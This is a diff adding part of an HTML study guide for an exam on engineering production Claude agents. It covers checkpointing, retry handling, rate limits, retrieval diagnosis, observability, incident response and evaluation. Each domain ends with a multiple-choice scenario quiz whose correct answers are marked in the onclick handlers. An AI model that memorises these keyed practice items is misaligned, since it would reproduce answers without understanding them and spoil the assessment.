+              </tr>
+            </tbody>
+          </table>
+        </div>
+
+        <div class="callout-grid">
+          <div class="callout-box">
+            <div class="callout-tag">Subagent vs. Agent Team vs. Workflow</div>
+            <p>A <strong>subagent</strong> returns a compact summary to its caller (low token cost). An <strong>agent-team teammate</strong> runs as a separate Claude instance that messages peers directly—use teams only when workers must actively discuss the work. A <strong>coded workflow</strong> orchestrates dozens to hundreds of agents with intermediate state held in script variables rather than context windows.</p>
+          </div>
+          <div class="callout-box callout-box--trap">
+            <div class="callout-tag">Exam Trap</div>
+            <p>Splitting a 6-tool single-domain agent into planner, executor, and reviewer subagents adds coordination overhead and duplicated context without improving quality. Add subagents only for <strong>context pollution</strong>, <strong>parallelizable work</strong>, or <strong>tool/domain specialization</strong>.</p>
+          </div>
+        </div>
+      </article>
+
+      <!-- 1.2 -->
+      <article class="subtopic-card" id="sub-1-2" data-keywords="durable execution checkpoint resume session id shared store idempotency key rewind git branch">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">1.2</span>
+            <h3 class="subtopic-title">Durable Execution, Checkpointing &amp; Idempotent Resume</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="1-2" aria-pressed="false" onclick="toggleSubtopicReview('1-2')">Mark reviewed</button>
+        </div>
+        <p>Long-running agents must survive container recycles, host patches, timeouts, and model version changes without losing completed work or firing duplicate external actions.</p>
+        <ul class="clean-list">
+          <li><strong>Persist transcripts outside the host:</strong> By default, the Agent SDK writes session transcripts to local files, which vanish when a container is replaced. Mirror transcripts to a <strong>shared store</strong> and resume explicitly by recorded <code>session_id</code> (never rely on bare <code>continue</code> without an ID, and never hold a worker process open polling for hours).</li>
+          <li><strong>Checkpoint after completion, never before:</strong> Mark a batch or item complete only <em>after</em> its writes succeed. Marking an item at start means a mid-step crash silently skips it on resume.</li>
+          <li><strong>Idempotency keys for external side effects:</strong> Generate and persist an idempotency key in the checkpoint <em>before</em> calling a dispatch or ledger API, then reuse that exact key on resume. Never ask the agent to inspect conversation history to guess whether a call already ran.</li>
+          <li><strong>Record model &amp; prompt versions:</strong> Store the model snapshot and prompt version alongside each checkpoint so mid-run resumes remain reproducible.</li>
+          <li><strong>File rewind limits in headless runs:</strong> <code>--rewind-files</code> snapshots expire after roughly 30 days and do <em>not</em> revert edits made by subagents to files the main conversation never touched—run unattended edits on a resettable Git branch.</li>
+        </ul>
+      </article>
+
+      <!-- 1.3 -->
+      <article class="subtopic-card" id="sub-1-3" data-keywords="workflow vs agent trace data harness client sdk agent sdk managed agents cli">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">1.3</span>
+            <h3 class="subtopic-title">Architecture &amp; Harness Selection at Scale</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="1-3" aria-pressed="false" onclick="toggleSubtopicReview('1-3')">Mark reviewed</button>
+        </div>
+        <p>Do not choose between a coded workflow and an agentic loop by intuition—let <strong>production trace data</strong> decide. When traces show that 85–92% of requests follow a handful of fixed, repeatable tool paths, route those common paths at intake to deterministic <strong>coded workflows</strong> and hand off only exploratory or unplanned cases to the agent.</p>
+        <p>Similarly, if an evaluation shows a single agent matches a multi-agent system on standard queries and multi-agent only wins on broad fan-out tasks, make the <strong>single agent your default</strong> and classify only fan-out queries to the orchestrator.</p>
+
+        <div class="table-wrap">
+          <table>
+            <thead>
+              <tr>
+                <th>Harness Option</th>
+                <th>Who Owns the Loop</th>
+                <th>When to Choose</th>
+              </tr>
+            </thead>
+            <tbody>
+              <tr>
+                <td><strong>Client SDK</strong></td>
+                <td>You write the loop (or use beta <code>tool_runner</code>)</td>
+                <td>Direct API access and full control over every call, typical for deterministic workflows.</td>
+              </tr>
+              <tr>
+                <td><strong>Agent SDK</strong></td>
+                <td>Library running Claude Code inside your Python/TS process</td>
+                <td>You want built-in tools, permission rules, sessions, hooks, and subagents in your own service.</td>
+              </tr>
+              <tr>
+                <td><strong>Managed Agents</strong></td>
+                <td>Anthropic hosts the harness and sandbox via API</td>
+                <td>You want the agent loop and sandbox hosted and configured directly through the Claude API.</td>
+              </tr>
+              <tr>
+                <td><strong>Claude Code CLI</strong></td>
+                <td>Interactive terminal interface</td>
+                <td>Interactive engineering or one-off tasks—not embedded production services.</td>
+              </tr>
+            </tbody>
+          </table>
+        </div>
+      </article>
+
+      <!-- 1.4 -->
+      <article class="subtopic-card" id="sub-1-4" data-keywords="context editing compaction memory_20250818 programmatic tool calling tool search deferred tool_addition">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">1.4</span>
+            <h3 class="subtopic-title">Context Policy, Compaction, Memory &amp; Tool Search</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="1-4" aria-pressed="false" onclick="toggleSubtopicReview('1-4')">Mark reviewed</button>
+        </div>
+        <p>When a long-running agent hits token ceilings or high input bills, pick the mechanism that matches what is actually filling the window:</p>
+        <ul class="clean-list">
+          <li><strong>Context editing &amp; programmatic tool calling:</strong> Use when bulky intermediate <em>tool results</em> (such as 300 ledger pages or log searches) bloat context. Programmatic tool calling keeps intermediate outputs out of Claude's context entirely (note: verify ZDR eligibility if regulated).</li>
+          <li><strong>Compaction (server threshold, on-demand, or client <code>compaction_control</code>):</strong> Summarizes older conversation turns automatically—useful for long histories, but summarization can drop exact exclusions or timestamps.</li>
+          <li><strong>Persistent Memory Tool (<code>memory_20250818</code>):</strong> Client-side file operations under <code>/memories</code> mapped to per-user or per-ticket storage. Use for facts that <em>must survive compaction and cross sessions</em> (always restrict file ops to <code>/memories</code> to block path traversal).</li>
+          <li><strong>Tool Search / Deferred Tools:</strong> Keeps large tool catalogs out of context until needed. Always keep at least one non-deferred tool in <code>tools</code> (deferring every tool returns HTTP 400 unless using the <code>inline-tools</code> header with <code>tool_addition</code>, which still triggers a cache miss).</li>
+          <li><strong>Subagents for reading:</strong> Isolate heavy document exploration inside a subagent so only the distilled answer enters the supervisor's context.</li>
+        </ul>
+      </article>
+
+      <!-- Domain 1 Scenario Check -->
+      <div class="scenario-box" id="quiz-d1">
+        <div class="scenario-header">
+          <span class="tag-amber">DOMAIN 01 SCENARIO CHECK</span>
+          <span class="dossier-meta">MULTI-AGENT &amp; DURABILITY</span>
+        </div>
+        <p><strong>Scenario:</strong> A supervisor agent dispatches three specialist subagents in parallel and later enters compaction before making its final decision, because each subagent returns multiple pages of raw chart excerpts. Auditors require every decision to trace back to the exact chart passage relied upon. Meanwhile, an unattended run sometimes crashes mid-dispatch and risks sending duplicate switching orders on restart. Which combination solves both issues?</p>
+        <div class="scenario-options">
+          <button type="button" class="option-btn" onclick="checkScenario('d1', 0, false)"><span class="option-letter">A</span><span>Raise the compaction threshold on the supervisor and instruct the agent on resume to read its conversation history to see if the switching order was already sent.</span></button>
+          <button type="button" class="option-btn" onclick="checkScenario('d1', 1, true)"><span class="option-letter">B</span><span>Have subagents return compact findings with passage/record IDs from stored sources, and save an idempotency key in the checkpoint before calling the dispatch API to reuse on resume.</span></button>
+          <button type="button" class="option-btn" onclick="checkScenario('d1', 2, false)"><span class="option-letter">C</span><span>Disable automatic resume for dispatch runs and keep the full multi-page excerpts inside the supervisor's memory file so compaction does not drop them.</span></button>
+        </div>
+        <div class="scenario-feedback" id="fb-d1"></div>
+      </div>
+    </section>
+
+    <!-- ================================================================== -->
+    <!-- DOMAIN 2 -->
+    <!-- ================================================================== -->
+    <section class="domain-section" id="domain-2" data-domain="2">
+      <div class="dossier-bar">
+        <div class="dossier-bar-left">
+          <span class="dossier-pill">DOMAIN 02</span>
+          <span class="dossier-meta">20% OF EXAM · ~12 SCORED QUESTIONS (HEAVIEST DOMAIN)</span>
+        </div>
+        <span class="dossier-meta" id="d2-counter">0 / 5 REVIEWED</span>
+      </div>
+      <h2 class="section-title">Production Integration, Reliability, and Knowledge Grounding</h2>
+      <p class="standfirst">Classify failures accurately before retrying, respect platform feature parity across fallbacks, relieve the binding throughput bottleneck, manage MCP changes safely, and diagnose retrieval quality stage by stage.</p>
+
+      <!-- 2.1 -->
+      <article class="subtopic-card" id="sub-2-1" data-keywords="retry 429 5xx 400 refusal stop_reason http 200 max_tokens context window fallbacks">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">2.1</span>
+            <h3 class="subtopic-title">Failure-Class Handling &amp; Refusals as a First-Class Event</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="2-1" aria-pressed="false" onclick="toggleSubtopicReview('2-1')">Mark reviewed</button>
+        </div>
+        <p>Official Anthropic SDKs automatically retry connection errors, <code>408</code>, <code>409</code>, <code>429</code>, and <code>5xx</code> (2 retries by default) with exponential backoff and honor <code>x-should-retry</code> and <code>retry-after</code>. However, mixed failures look identical at a naive call site and demand opposite responses:</p>
+
+        <div class="table-wrap">
+          <table>
+            <thead>
+              <tr>
+                <th>Signal at Call Site</th>
+                <th>What Happened</th>
+                <th>Required Handling</th>
+              </tr>
+            </thead>
+            <tbody>
+              <tr>
+                <td><code>429</code> with <code>retry-after</code> / <code>529 overloaded_error</code></td>
+                <td>Transient rate limit or capacity overload.</td>
+                <td>Retry with <strong>exponential backoff + jitter</strong>, honoring <code>retry-after</code> and <code>x-should-retry</code>, bounded by max attempts and a retry budget.</td>
+              </tr>
+              <tr>
+                <td><code>429</code> with <code>enforced_spend_limit_reached</code> (no <code>retry-after</code>)</td>
+                <td>Monthly or workspace spend cap hit.</td>
+                <td><strong>Stop retrying immediately</strong>—requests will keep failing until access resumes or budget/tier is raised.</td>
+              </tr>
+              <tr>
+                <td><code>400 invalid_request_error</code></td>
+                <td>Malformed request or schema violation.</td>
+                <td>Fix the payload or schema; never retry unchanged.</td>
+              </tr>
+              <tr>
+                <td><strong>HTTP 200</strong> with <code>stop_reason: "refusal"</code></td>
+                <td>Safety refusal (note: arrives as HTTP 200, sometimes mid-stream!).</td>
+                <td>Always inspect <code>stop_reason</code> before parsing content; discard partial stream output. Route to human review with refusal details, or configure <code>fallbacks: "default"</code> (remembering <code>fallbacks</code> does <em>not</em> cascade into tool-execution subagent calls). Never retry the same model with a "this is newsworthy" note.</td>
+              </tr>
+              <tr>
+                <td><strong>HTTP 200</strong> with <code>stop_reason: "max_tokens"</code> or <code>model_context_window_exceeded</code></td>
+                <td>Output truncated or context exhausted.</td>
+                <td>Do not present as complete. Increase <code>max_tokens</code>, switch to concise structured output, or trim/compact input.</td>
+              </tr>
+            </tbody>
+          </table>
+        </div>
+      </article>
+
+      <!-- 2.2 -->
+      <article class="subtopic-card" id="sub-2-2" data-keywords="backoff jitter retry budget circuit breaker graceful degradation fallback feature parity cold cache">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">2.2</span>
+            <h3 class="subtopic-title">Resilience Patterns &amp; Cross-Platform Fallback Caveats</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="2-2" aria-pressed="false" onclick="toggleSubtopicReview('2-2')">Mark reviewed</button>
+        </div>
+        <ul class="clean-list">
+          <li><strong>Exponential backoff with jitter + retry budgets:</strong> Jitter prevents synchronized retry storms; capping retries at a budget (e.g., at most 10% extra traffic) stops a partial outage from tripling load.</li>
+          <li><strong>Circuit breakers &amp; graceful degradation:</strong> After N failures in a window, trip the breaker for a cooldown, fail fast or degrade (cached response, smaller model, reduced toolset, or human handoff), then half-open to probe recovery.</li>
+          <li><strong>Three hidden traps in fallback chains (cross-model, cross-region, API ↔ Bedrock/Vertex/Foundry):</strong>
+            (1) <em>Feature parity:</em> A fallback platform that lacks structured outputs, a server tool, or a beta header can silently drop the feature and return wrong answers without throwing an error—test every fallback path.
+            (2) <em>Behavior differences:</em> Secondary models answer differently—run your eval suite on fallbacks too.
+            (3) <em>Cold prompt caches:</em> Prompt caches are per-model and per-platform, so failover triggers cold-cache cost and TTFT spikes.</li>
+        </ul>
+      </article>
+
+      <!-- 2.3 -->
+      <article class="subtopic-card" id="sub-2-3" data-keywords="binding constraint itpm rpm batch api prompt cache multi-tenant queue backpressure workspace">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">2.3</span>
+            <h3 class="subtopic-title">Binding Constraints, Batch Economics &amp; Multi-Tenant Quotas</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="2-3" aria-pressed="false" onclick="toggleSubtopicReview('2-3')">Mark reviewed</button>
+        </div>
+        <p>Inspect rate-limit headers before tuning throughput. Optimizing the wrong ceiling buys nothing:</p>
+        <div class="callout-grid">
+          <div class="callout-box">
+            <div class="callout-tag">ITPM vs. RPM vs. Cost</div>
+            <p><strong>Input tokens near zero with RPM headroom:</strong> ITPM binds. Enable <strong>prompt caching</strong>—<strong>cache reads do not count toward ITPM</strong> (cache writes count once), multiplying effective input throughput. <strong>Requests near zero at minute start:</strong> RPM binds—pace bursty scheduling. <strong>No 429s and 24h+ slack:</strong> Cost binds—use the <strong>Message Batches API</strong> (50% off, separate rate limits, completes/expires within 24h). Splitting calls across multiple API keys never raises org-wide limits.</p>
+          </div>
+          <div class="callout-box callout-box--rule">
+            <div class="callout-tag">Multi-Tenant Isolation</div>
+            <p>Move bulk batch jobs (e.g., 50,000-document reviews) to a separate asynchronous lane so they cannot starve interactive user queues. Use reserved capacity shares with idle-capacity borrowing (up to a ceiling) or workspace ceilings + backpressure on low-severity traffic so critical alerts stay fast.</p>
+          </div>
+        </div>
+      </article>
+
+      <!-- 2.4 -->
+      <article class="subtopic-card" id="sub-2-4" data-keywords="mcp auth audience token passthrough tool-list-changed structured error prompt versioning migration">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">2.4</span>
+            <h3 class="subtopic-title">Production MCP, Tool Evolution &amp; Progressive Rollout</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="2-4" aria-pressed="false" onclick="toggleSubtopicReview('2-4')">Mark reviewed</button>
+        </div>
+        <ul class="clean-list">
+          <li><strong>MCP token audience isolation:</strong> The MCP authorization spec requires each server to validate that incoming tokens were issued specifically for its intended audience and forbids token pass-through. A gateway serving 9 MCP servers must obtain a <strong>separate audience-bound token per server</strong> so a token stolen from one server fails on the other eight.</li>
+          <li><strong>Zero-downtime tool removal/renaming:</strong> Long-running agents cache the tool list at session start. When retiring a tool without coordinated client restarts: (1) emit a <code>tool-list-changed</code> notification so active clients re-fetch definitions, and (2) return a <strong>structured error naming the replacement tool and advising a retry</strong> (never return an empty success response!).</li>
+          <li><strong>Prompts as versioned config artifacts:</strong> Store prompts outside application code with one-step rollback and log the prompt version with every decision record. Pin dated model snapshots and promote new snapshots only after regression evals pass on replayed traffic.</li>
+        </ul>
+      </article>
+
+      <!-- 2.5 -->
+      <article class="subtopic-card" id="sub-2-5" data-keywords="retrieval rag agentic search hybrid rerank contextual retrieval query rewrite citations groundedness">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">2.5</span>
+            <h3 class="subtopic-title">Retrieval at Scale &amp; Stage-by-Stage Grounding Diagnosis</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="2-5" aria-pressed="false" onclick="toggleSubtopicReview('2-5')">Mark reviewed</button>
+        </div>
+        <p>When a grounded assistant hallucinates or misses facts, diagnose by stage: <strong>Ingestion/Chunking → Recall@k → Ranking → Groundedness</strong>.</p>
+        <div class="table-wrap">
+          <table>
+            <thead>
+              <tr>
+                <th>Observed Failure</th>
+                <th>Root Stage</th>
+                <th>Targeted Fix</th>
+              </tr>
+            </thead>
+            <tbody>
+              <tr>
+                <td>Exact error codes (<code>E-4021</code>) or part numbers rank below position 200 in dense vector search</td>
+                <td>Retrieval / Ranking</td>
+                <td>Switch to <strong>hybrid keyword + semantic search</strong>, then score top candidates with a <strong>reranker</strong>. (Loosening similarity thresholds or adding prompt rules cannot retrieve missing chunks.)</td>
+              </tr>
+              <tr>
+                <td>Chunks from different years/editions tie in similarity after being split from document headers</td>
+                <td>Ingestion / Chunking</td>
+                <td>Apply <strong>Contextual Retrieval</strong>—prepend document title, program name, and effective period to each chunk before embedding/indexing.</td>
+              </tr>
+              <tr>
+                <td>Conversational follow-ups (<em>"and in Germany?"</em>) fail retrieval while standalone questions succeed</td>
+                <td>Query Formulation</td>
+                <td>Have Claude <strong>rewrite each turn into a standalone query</strong> using conversation history prior to retrieval.</td>
+              </tr>
+              <tr>
+                <td>Repealed policies still appear in answers despite prompt asking for newest</td>
+                <td>Data / Index Layer</td>
+                <td>Remove repealed pages or filter retrieval by a metadata status field at the <strong>data layer</strong>.</td>
+              </tr>
+              <tr>
+                <td>Cross-reference multi-hop questions fail under single-shot RAG</td>
+                <td>Retrieval Architecture</td>
+                <td>Route multi-hop queries to <strong>agentic search</strong> while keeping simple lookups on fast RAG, based on measured accuracy/latency.</td>
+              </tr>
+              <tr>
+                <td>Auditors cannot verify claims against free-text quotes</td>
+                <td>Grounding</td>
+                <td>Pass each chunk as its own document with the <strong>Citations API</strong> enabled (returns exact cited text &amp; location), allow uncertainty declaration, and flag unsupported numeric claims.</td>
+              </tr>
+            </tbody>
+          </table>
+        </div>
+      </article>
+
+      <!-- Domain 2 Scenario Check -->
+      <div class="scenario-box" id="quiz-d2">
+        <div class="scenario-header">
+          <span class="tag-amber">DOMAIN 02 SCENARIO CHECK</span>
+          <span class="dossier-meta">THROUGHPUT &amp; RELIABILITY</span>
+        </div>
+        <p><strong>Scenario:</strong> A customs-compliance Q&amp;A service sends the exact same 30,000-token policy manual (updated quarterly) plus a short question at 40 requests/minute. Peak traffic stays well below the RPM limit, and output-token headroom is untouched, yet <code>429</code> errors spike during sustained peaks with <code>input-tokens-remaining</code> near zero. What directly relieves the bottleneck?</p>
+        <div class="scenario-options">
+          <button type="button" class="option-btn" onclick="checkScenario('d2', 0, false)"><span class="option-letter">A</span><span>Split requests evenly across five separate API keys within the same organization to multiply rate-limit headroom.</span></button>
+          <button type="button" class="option-btn" onclick="checkScenario('d2', 1, true)"><span class="option-letter">B</span><span>Enable prompt caching on the 30,000-token manual prefix so repeated requests hit cache reads, which do not count toward ITPM.</span></button>
+          <button type="button" class="option-btn" onclick="checkScenario('d2', 2, false)"><span class="option-letter">C</span><span>Truncate the policy manual to its top 5 retrieved chunks without changing caching, because compliance rules only require high-similarity excerpts.</span></button>
+        </div>
+        <div class="scenario-feedback" id="fb-d2"></div>
+      </div>
+    </section>
+
+    <!-- ================================================================== -->
+    <!-- DOMAIN 3 -->
+    <!-- ================================================================== -->
+    <section class="domain-section" id="domain-3" data-domain="3">
+      <div class="dossier-bar">
+        <div class="dossier-bar-left">
+          <span class="dossier-pill">DOMAIN 03</span>
+          <span class="dossier-meta">12% OF EXAM · ~7 SCORED QUESTIONS</span>
+        </div>
+        <span class="dossier-meta" id="d3-counter">0 / 3 REVIEWED</span>
+      </div>
+      <h2 class="section-title">Observability and Production Monitoring</h2>
+      <p class="standfirst">Instrument the full agent loop within privacy rules, catch silent quality drift after model updates, and avoid sampling biases when analyzing high-volume traces.</p>
+
+      <!-- 3.1 -->
+      <article class="subtopic-card" id="sub-3-1" data-keywords="telemetry otel opentelemetry traceparent zdr metadata only cache_read_input_tokens blended price">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">3.1</span>
+            <h3 class="subtopic-title">Distributed Traces, Usage Breakdown &amp; ZDR Telemetry</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="3-1" aria-pressed="false" onclick="toggleSubtopicReview('3-1')">Mark reviewed</button>
+        </div>
+        <ul class="clean-list">
+          <li><strong>Propagate trace context across async workers:</strong> Embed the <code>tool_use</code> span's trace context inside job queue messages so external tool workers start child spans that nest cleanly under the orchestrator trace.</li>
+          <li><strong>Never compute spend from a blended token price:</strong> A single total-token sum hides caching and overstates invoices. Record <code>input_tokens</code>, <code>cache_creation_input_tokens</code>, <code>cache_read_input_tokens</code>, and <code>output_tokens</code> separately—alongside the <strong>served model ID</strong> and prompt version.</li>
+          <li><strong>ZDR covers Anthropic, not your telemetry vendor:</strong> Zero Data Retention governs what Anthropic stores, not what an external observability SaaS keeps for 13 months. In OpenTelemetry/SDK tracing under privacy rules, configure <strong>metadata-only mode</strong> (records IDs, timing, status, and token counts while excluding raw prompts and responses).</li>
+        </ul>
+      </article>
+
+      <!-- 3.2 -->
+      <article class="subtopic-card" id="sub-3-2" data-keywords="sli slo burn rate drift model update behavioral regression per-tenant">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">3.2</span>
+            <h3 class="subtopic-title">LLM-Specific SLIs, Burn-Rate Alerts &amp; Silent Drift</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="3-2" aria-pressed="false" onclick="toggleSubtopicReview('3-2')">Mark reviewed</button>
+        </div>
+        <p>Standard infrastructure metrics (HTTP 200s, latency, refusal counts) stay green even when a prompt or model update silently drops policy exclusions or doubles unnecessary human escalations.</p>
+        <div class="callout-grid">
+          <div class="callout-box">
+            <div class="callout-tag">Detecting Silent Drift</div>
+            <p>Track behavioral SLIs (answer length, tool-call counts, escalation/deferral rate) and score a live sample with a calibrated grader <strong>broken down by topic and prompt/model version</strong>. Alert on sustained burn-rate drops rather than single-point noise.</p>
+          </div>
+          <div class="callout-box callout-box--trap">
+            <div class="callout-tag">Global Average Blind Spot</div>
+            <p>A 99.7% global success rate can mask a 3-day 100% failure for one mid-sized tenant. Define <strong>per-tier SLIs with automated per-tenant alerting</strong> for contracted customers rather than relying on dashboards someone must remember to open.</p>
+          </div>
+        </div>
+      </article>
+
+      <!-- 3.3 -->
+      <article class="subtopic-card" id="sub-3-3" data-keywords="tail-based sampling error-biased sampling cohort analysis systematic issue">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">3.3</span>
+            <h3 class="subtopic-title">Trace Analysis at Volume &amp; Sampling Distortion</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="3-3" aria-pressed="false" onclick="toggleSubtopicReview('3-3')">Mark reviewed</button>
+        </div>
+        <p>At thousands of traces per minute, reading traces individually never surfaces a 3% systemic bug. Aggregate traces by model version, prompt version, tool, tenant, and document format (<strong>failure-cohort analysis</strong>) to quantify what failing runs share.</p>
+        <p><strong>The Error-Biased Retention Trap:</strong> Keeping 100% of error traces and only 1% of successful traces preserves debugging visibility, but computing failure rates directly from that stored pool makes a 0.8% outage look like a 31% failure rate. Fix this by computing rates from <strong>always-on run counters</strong>, or by storing a <strong>fixed-rate random sample of all runs with its sampling rate recorded</strong> alongside the 100% error pool.</p>
+      </article>
+
+      <!-- Domain 3 Scenario Check -->
+      <div class="scenario-box" id="quiz-d3">
+        <div class="scenario-header">
+          <span class="tag-amber">DOMAIN 03 SCENARIO CHECK</span>
+          <span class="dossier-meta">TRACE SAMPLING &amp; DRIFT</span>
+        </div>
+        <p><strong>Scenario:</strong> After adopting error-biased trace retention (saving nearly every failed trace and a tiny share of successes), a trace-derived dashboard reports a 31% failure rate while always-on execution counters show 0.8%. Meanwhile, a finance dashboard multiplying total tokens by a single blended rate overstates spend by 30% whenever prompt caching improves. Which two fixes address both issues?</p>
+        <div class="scenario-options">
+          <button type="button" class="option-btn" onclick="checkScenario('d3', 0, false)"><span class="option-letter">A</span><span>Drop error retention to 1% to match successes, and apply a static 0.70 correction multiplier to the blended token rate.</span></button>
+          <button type="button" class="option-btn" onclick="checkScenario('d3', 1, true)"><span class="option-letter">B</span><span>Keep every error trace plus a fixed-rate random sample of all runs with its rate recorded (or compute rates from run counters), and record/price uncached input, cache creation, cache read, and output tokens separately.</span></button>
+          <button type="button" class="option-btn" onclick="checkScenario('d3', 2, false)"><span class="option-letter">C</span><span>Retain the slowest 5% of successful traces alongside errors, and switch telemetry from client spans to the Usage and Cost API only for latency tracking.</span></button>
+        </div>
+        <div class="scenario-feedback" id="fb-d3"></div>
+      </div>
+    </section>
+
+    <!-- ================================================================== -->
+    <!-- DOMAIN 4 -->
+    <!-- ================================================================== -->
+    <section class="domain-section" id="domain-4" data-domain="4">
+      <div class="dossier-bar">
+        <div class="dossier-bar-left">
+          <span class="dossier-pill">DOMAIN 04</span>
+          <span class="dossier-meta">10% OF EXAM · ~6 SCORED QUESTIONS</span>
+        </div>
+        <span class="dossier-meta" id="d4-counter">0 / 2 REVIEWED</span>
+      </div>
+      <h2 class="section-title">Advanced Debugging and Incident Response</h2>
+      <p class="standfirst">Isolate whether a failure lives in the model, harness, tool, or data before patching—and always restore service before investigating the root cause.</p>
+
+      <!-- 4.1 -->
+      <article class="subtopic-card" id="sub-4-1" data-keywords="isolate origin model harness tool data non-deterministic repeated trials timeout rate">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">4.1</span>
+            <h3 class="subtopic-title">Isolating Failure Origins &amp; Non-Deterministic Bugs</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="4-1" aria-pressed="false" onclick="toggleSubtopicReview('4-1')">Mark reviewed</button>
+        </div>
+        <p>Every complex production failure originates in one of four layers: <strong>Model output</strong> (reasoning, refusal, hallucination), <strong>Agent harness</strong> (compaction, tool loop, permission check, fallback wiring), <strong>Tools</strong> (timeout, stale schema, side effect), or <strong>Data</strong> (stale index, missing chunk metadata).</p>
+        <ul class="clean-list">
+          <li><strong>Reproducing rare/flaky bugs:</strong> If a failing prompt succeeds on one manual rerun, it is not fixed! Run <strong>repeated trials</strong> across the failing input class to establish a measured failure rate and capture failing traces for diagnosis.</li>
+          <li><strong>Measure spans, don't ask the model:</strong> To know if a tool is timing out more often independent of traffic growth, calculate the <strong>daily timeout rate across tool-call spans</strong>—never ask the model to explain why a step failed.</li>
+          <li><strong>Check <code>stop_reason</code> and <code>pause_turn</code>:</strong> Inspect whether a truncated agent loop ended from a refusal, token ceiling, or server-tool pause rather than a model logic error.</li>
+        </ul>
+      </article>
+
+      <!-- 4.2 -->
+      <article class="subtopic-card" id="sub-4-2" data-keywords="rollback mitigate first postmortem regression eval monitoring">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">4.2</span>
+            <h3 class="subtopic-title">Incident Mitigation First &amp; Blameless Learning Loops</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="4-2" aria-pressed="false" onclick="toggleSubtopicReview('4-2')">Mark reviewed</button>
+        </div>
+        <div class="callout-grid">
+          <div class="callout-box callout-box--rule">
+            <div class="callout-tag">Golden Sequence During an Active Regression</div>
+            <p><strong>1. Mitigate first:</strong> Flip the config flag or roll back to the last known-good prompt/model snapshot in seconds, and confirm quality recovers. <strong>2. Communicate:</strong> Notify affected teams or customers cleanly. <strong>3. Root-cause offline:</strong> Never iterate on prompts in production while users absorb bad outputs, and don't shut off the entire service if a working prior version exists.</p>
+          </div>
+          <div class="callout-box">
+            <div class="callout-tag">Closing the Loop</div>
+            <p>A blameless postmortem cannot stop at "updated the prompt." Every incident must add (a) a <strong>regression evaluation</strong> reproducing the exact failed behavior (including tool actions and edge conditions) and (b) <strong>automated monitoring/reconciliation alerts</strong> that catch the failure before downstream harm occurs.</p>
+          </div>
+        </div>
+      </article>
+
+      <!-- Domain 4 Scenario Check -->
+      <div class="scenario-box" id="quiz-d4">
+        <div class="scenario-header">
+          <span class="tag-amber">DOMAIN 04 SCENARIO CHECK</span>
+          <span class="dossier-meta">INCIDENT TRIAGE</span>
+        </div>
+        <p><strong>Scenario:</strong> Two hours after a routine prompt update, sampled escalation accuracy drops from 94% to 71% and customer complaints rise. The previous prompt ran stably for weeks and can be restored via a config flag in seconds, though engineers do not yet know which instruction caused the drop. What is the first action?</p>
+        <div class="scenario-options">
+          <button type="button" class="option-btn" onclick="checkScenario('d4', 0, true)"><span class="option-letter">A</span><span>Roll back immediately to the previous prompt version, confirm escalation accuracy recovers, inform stakeholders, and then diagnose the failing traces offline to build regression cases.</span></button>
+          <button type="button" class="option-btn" onclick="checkScenario('d4', 1, false)"><span class="option-letter">B</span><span>Keep the new prompt live for 24 hours while replaying traces so engineers can pinpoint the exact faulty instruction before making any change.</span></button>
+          <button type="button" class="option-btn" onclick="checkScenario('d4', 2, false)"><span class="option-letter">C</span><span>Route all traffic to a larger model tier immediately while leaving the new prompt active.</span></button>
+        </div>
+        <div class="scenario-feedback" id="fb-d4"></div>
+      </div>
+    </section>
+
+    <!-- ================================================================== -->
+    <!-- DOMAIN 5 -->
+    <!-- ================================================================== -->
+    <section class="domain-section" id="domain-5" data-domain="5">
+      <div class="dossier-bar">
+        <div class="dossier-bar-left">
+          <span class="dossier-pill">DOMAIN 05</span>
+          <span class="dossier-meta">12% OF EXAM · ~7 SCORED QUESTIONS</span>
+        </div>
+        <span class="dossier-meta" id="d5-counter">0 / 3 REVIEWED</span>
+      </div>
+      <h2 class="section-title">Evaluation Engineering and Quality Assurance</h2>
+      <p class="standfirst">Grade agent actions and grounding rather than final prose alone, keep suites fresh against saturation and contamination, calibrate LLM judges against human labels before gating, and stratify online traffic.</p>
+
+      <!-- 5.1 -->
+      <article class="subtopic-card" id="sub-5-1" data-keywords="offline eval coverage gap saturation contamination slice tool calls turns groundedness recall">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">5.1</span>
+            <h3 class="subtopic-title">Offline Eval Coverage, Release Gates &amp; Suite Hygiene</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="5-1" aria-pressed="false" onclick="toggleSubtopicReview('5-1')">Mark reviewed</button>
+        </div>
+        <ul class="clean-list">
+          <li><strong>Eval the trajectory, not just the answer:</strong> Pass/fail grading on final text misses an agent that loops 15 times over the same file or restarts a forbidden production database while writing a neat report. Add gates on <strong>tool calls, agent turns, token budgets, policy compliance on tool actions, retrieval recall@k, and claim-level groundedness</strong>.</li>
